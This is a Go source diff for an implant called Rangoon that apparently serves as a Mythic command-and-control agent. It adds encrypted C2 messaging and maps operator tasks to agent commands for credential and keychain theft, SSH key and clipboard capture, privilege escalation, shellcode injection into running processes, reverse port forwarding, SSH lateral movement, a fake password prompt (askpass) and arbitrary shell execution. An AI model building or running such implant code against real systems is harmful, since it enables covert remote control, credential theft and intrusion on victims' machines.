@@ -15,6 +15,7 @@ import (
 	"time"
 
 	"rangoon/internal/config"
+	"rangoon/internal/mythiccrypto"
 	"rangoon/internal/protocol"
 )
 
@@ -61,6 +62,8 @@ type mythicTask struct {
 type mythicResponse struct {
 	TaskID     string `json:"task_id"`
 	UserOutput string `json:"user_output,omitempty"`
+	Stdout     string `json:"stdout,omitempty"`
+	Stderr     string `json:"stderr,omitempty"`
 	Status     string `json:"status,omitempty"`
 	Completed  bool   `json:"completed"`
 }
@@ -70,6 +73,11 @@ func (a *agent) runMythicHTTP() error {
 	if payloadUUID == "" {
 		return fmt.Errorf("mythic-http requires config.MythicPayloadUUID; build with -payload-uuid")
 	}
+	key, err := mythicConfiguredKey()
+	if err != nil {
+		return err
+	}
+	a.mythicKey = key
 
 	callbackUUID, err := a.mythicCheckin(payloadUUID)
 	if err != nil {
@@ -164,7 +172,7 @@ func (a *agent) mythicGetTasking(callbackUUID string, responses []mythicResponse
 }
 
 func (a *agent) mythicPost(outerUUID string, msg any, out any) error {
-	body, err := mythicPackPlaintext(outerUUID, msg)
+	body, err := mythicPack(outerUUID, msg, a.mythicKey)
 	if err != nil {
 		return err
 	}
@@ -187,8 +195,53 @@ func (a *agent) mythicPost(outerUUID string, msg any, out any) error {
 	if err != nil {
 		return err
 	}
-	_, err = mythicUnpackPlaintext(respBody, out)
+	_, err = mythicUnpack(respBody, out, a.mythicKey)
 	return err
+}
+
+// mythicConfiguredKey parses the build-time crypto settings. A nil key
+// with a nil error means plaintext MVP mode.
+func mythicConfiguredKey() ([]byte, error) {
+	switch ct := strings.ToLower(strings.TrimSpace(config.MythicCryptoType)); ct {
+	case "", "none":
+		return nil, nil
+	case "aes256_hmac":
+		return mythiccrypto.ParseKey(config.MythicEncKey)
+	default:
+		return nil, fmt.Errorf("mythic-http: unsupported crypto type %q (want none or aes256_hmac)", config.MythicCryptoType)
+	}
+}
+
+// mythicPack builds a request body for the configured crypto mode:
+// plaintext MVP (no key) or Mythic aes256_hmac (UUID + sealed blob).
+func mythicPack(outerUUID string, msg any, key []byte) ([]byte, error) {
+	if key == nil {
+		return mythicPackPlaintext(outerUUID, msg)
+	}
+	j, err := json.Marshal(msg)
+	if err != nil {
+		return nil, err
+	}
+	body, err := mythiccrypto.SealMessage(outerUUID, key, j)
+	if err != nil {
+		return nil, err
+	}
+	return []byte(body), nil
+}
+
+// mythicUnpack is the response side of mythicPack.
+func mythicUnpack(body []byte, out any, key []byte) (string, error) {
+	if key == nil {
+		return mythicUnpackPlaintext(body, out)
+	}
+	prefix, msg, err := mythiccrypto.OpenMessage(key, string(body))
+	if err != nil {
+		return "", err
+	}
+	if err := json.Unmarshal(msg, out); err != nil {
+		return "", err
+	}
+	return prefix, nil
 }
 
 func mythicPackPlaintext(outerUUID string, msg any) ([]byte, error) {
@@ -240,7 +293,19 @@ func rangoonTaskFromMythic(task mythicTask) (protocol.Task, error) {
 	if err != nil {
 		return protocol.Task{}, err
 	}
-	return protocol.Task{ID: task.ID, Cmd: task.Command, Args: args}, nil
+	cmd := strings.ToLower(strings.TrimSpace(task.Command))
+	if alias, ok := mythicCommandAlias[cmd]; ok {
+		cmd = alias
+	}
+	return protocol.Task{ID: task.ID, Cmd: cmd, Args: args}, nil
+}
+
+// mythicCommandAlias maps Mythic command names to different native
+// Rangoon commands where the semantics differ.
+var mythicCommandAlias = map[string]string{
+	// Rangoon's read returns base64 for transfers; Mythic cat displays
+	// file contents, so route it through the shell instead.
+	"cat": "shell",
 }
 
 func rangoonArgsFromMythic(command string, rawParams string) ([]string, error) {
@@ -262,15 +327,21 @@ func rangoonArgsFromMythic(command string, rawParams string) ([]string, error) {
 	}
 
 	switch command {
-	case "info", "sysinfo", "pwd", "ps", "exit":
+	case "info", "sysinfo", "pwd", "ps", "exit", "env", "netstat", "interfaces",
+		"routes", "disk_usage", "defenses", "creds", "rspawn", "tcc", "keychain",
+		"ps_net", "privesc", "persist_list", "wifi", "browser_history", "id_rsa",
+		"clipboard", "clipboard_watch":
 		return nil, nil
-	case "ls":
+	case "cat", "ls":
 		path := stringParam(params, "path")
 		if path == "" {
 			path = stringParam(params, "raw")
 		}
 		if path == "" {
 			path = "."
+		}
+		if command == "cat" {
+			return []string{"cat", path}, nil
 		}
 		return []string{path}, nil
 	case "cd":
@@ -282,6 +353,144 @@ func rangoonArgsFromMythic(command string, rawParams string) ([]string, error) {
 			return nil, fmt.Errorf("cd requires path")
 		}
 		return []string{path}, nil
+	case "rm":
+		path := stringParam(params, "path")
+		if path == "" {
+			path = stringParam(params, "raw")
+		}
+		if path == "" {
+			return nil, fmt.Errorf("rm requires path")
+		}
+		return []string{path}, nil
+	case "find":
+		path := stringParam(params, "path")
+		if path == "" {
+			path = "."
+		}
+		args := []string{path}
+		if pattern := stringParam(params, "pattern"); pattern != "" {
+			args = append(args, pattern)
+		}
+		return args, nil
+	case "service_status":
+		name := stringParam(params, "name")
+		if name == "" {
+			name = stringParam(params, "raw")
+		}
+		if name == "" {
+			return nil, fmt.Errorf("service_status requires a service name")
+		}
+		return []string{name}, nil
+	case "keychain_find":
+		service := stringParam(params, "service")
+		if service == "" {
+			service = stringParam(params, "name")
+		}
+		if service == "" {
+			service = stringParam(params, "raw")
+		}
+		if service == "" {
+			return nil, fmt.Errorf("keychain_find requires a service name")
+		}
+		return []string{service}, nil
+	case "spotlight":
+		query := stringParam(params, "query")
+		if query == "" {
+			query = stringParam(params, "raw")
+		}
+		if query == "" {
+			return nil, fmt.Errorf("spotlight requires a query")
+		}
+		return []string{query}, nil
+	case "shell":
+		line := stringParam(params, "command_line")
+		if line == "" {
+			line = stringParam(params, "raw")
+		}
+		if line == "" {
+			return nil, fmt.Errorf("shell requires a command line")
+		}
+		return []string{line}, nil
+	case "exec":
+		program := stringParam(params, "program")
+		if program == "" {
+			return nil, fmt.Errorf("exec requires a program")
+		}
+		args := []string{program}
+		if rest := stringParam(params, "arguments"); rest != "" {
+			args = append(args, strings.Fields(rest)...)
+		}
+		return args, nil
+	case "portscan":
+		host := stringParam(params, "host")
+		if host == "" {
+			return nil, fmt.Errorf("portscan requires a host")
+		}
+		ports := stringParam(params, "ports")
+		args := []string{host}
+		if ports != "" {
+			args = append(args, strings.FieldsFunc(ports, func(r rune) bool {
+				return r == ',' || r == ' '
+			})...)
+		}
+		return args, nil
+	case "rportfwd":
+		port := stringParam(params, "port")
+		host := stringParam(params, "host")
+		dport := stringParam(params, "dport")
+		if port == "" || host == "" || dport == "" {
+			return nil, fmt.Errorf("rportfwd requires port, host and dport")
+		}
+		return []string{port, host, dport}, nil
+	case "link_tcp":
+		port := stringParam(params, "port")
+		if port == "" {
+			return nil, fmt.Errorf("link_tcp requires a port")
+		}
+		return []string{port}, nil
+	case "rspawnto":
+		path := stringParam(params, "path")
+		if path == "" {
+			path = stringParam(params, "program")
+		}
+		if path == "" {
+			return nil, fmt.Errorf("rspawnto requires an executable path")
+		}
+		args := []string{path}
+		if rest := stringParam(params, "arguments"); rest != "" {
+			args = append(args, strings.Fields(rest)...)
+		}
+		return args, nil
+	case "rinject":
+		pid := stringParam(params, "pid")
+		hex := stringParam(params, "hexshell")
+		if pid == "" || hex == "" {
+			return nil, fmt.Errorf("rinject requires pid and hexshell (file-based shellcode is not yet supported through Mythic)")
+		}
+		if !strings.HasPrefix(hex, "hex:") {
+			hex = "hex:" + hex
+		}
+		return []string{pid, hex}, nil
+	case "sshexec":
+		host := stringParam(params, "host")
+		user := stringParam(params, "username")
+		key := stringParam(params, "key_path")
+		cmd := stringParam(params, "command")
+		if host == "" || user == "" || key == "" || cmd == "" {
+			return nil, fmt.Errorf("sshexec requires host, username, key_path and command")
+		}
+		return []string{host, user, key, cmd}, nil
+	case "jxa", "osa":
+		script := stringParam(params, "script")
+		if script == "" {
+			script = stringParam(params, "raw")
+		}
+		if script == "" {
+			return nil, fmt.Errorf("%s requires a script", command)
+		}
+		return []string{script}, nil
+	case "askpass":
+		return []string{stringParam(params, "text")}, nil
 	case "sleep":
 		seconds := stringParam(params, "seconds")
 		jitter := stringParam(params, "jitter")
@@ -302,19 +511,21 @@ func rangoonArgsFromMythic(command string, rawParams string) ([]string, error) {
 		}
 		return []string{seconds, jitter}, nil
 	default:
-		return nil, fmt.Errorf("unsupported Mythic MVP command: %s", command)
+		return nil, fmt.Errorf("unsupported Mythic command: %s", command)
 	}
 }
 
 func mythicResponseFromRangoon(result protocol.Result) mythicResponse {
 	resp := mythicResponse{TaskID: result.TaskID, Completed: true}
 	if result.Error != "" {
-		resp.Status = "error: " + result.Error
+		resp.Status = "error"
 		resp.UserOutput = result.Error
+		resp.Stderr = result.Error
 		return resp
 	}
 	resp.Status = "success"
 	resp.UserOutput = result.Data
+	resp.Stdout = result.Data
 	return resp
 }
 
@@ -341,7 +552,7 @@ func stringParam(params map[string]any, key string) string {
 func splitMetaAddrs(raw string) []string {
 	var out []string
 	for _, part := range strings.Split(raw, ",") {
-		part = strings.TrimSpace(part)
+		part = metadataIPString(part)
 		if part != "" {
 			out = append(out, part)
 		}
